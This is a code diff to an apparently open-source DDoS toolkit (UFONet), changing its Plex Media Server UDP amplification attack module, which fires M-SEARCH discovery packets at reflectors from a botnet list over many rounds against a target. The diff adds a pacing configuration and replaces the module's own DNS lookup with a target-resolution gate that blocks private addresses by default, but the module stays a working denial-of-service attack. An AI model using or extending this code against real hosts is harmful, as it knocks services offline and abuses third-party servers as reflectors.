@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -24,7 +25,8 @@ except ImportError:
 plex_file = "botnet/plex.txt"
 
 # UFONet Plex Media Server Amplification (REEL) - amp factor ~5x (UDP/32414, GDM discovery)
-def reelize(ip, rounds):
+def reelize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -37,6 +39,7 @@ def reelize(ip, rounds):
             return
         payload = b'M-SEARCH * HTTP/1.1\r\n\r\n'
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [REEL] Threading 'film' ["+str(n)+"] through the projector! -> [SLOWING!]")
             for r in reflectors:
@@ -51,23 +54,13 @@ def reelize(ip, rounds):
         print("[Error] [AI] [REEL] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class PLEX(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] Plex Amplification (REEL) is ready to fire: [", rounds, "films ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [REEL] Targeting 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [REEL] " + str(_gate))
             return
-        reelize(ip, rounds)
+        reelize(ip, rounds, cfg)
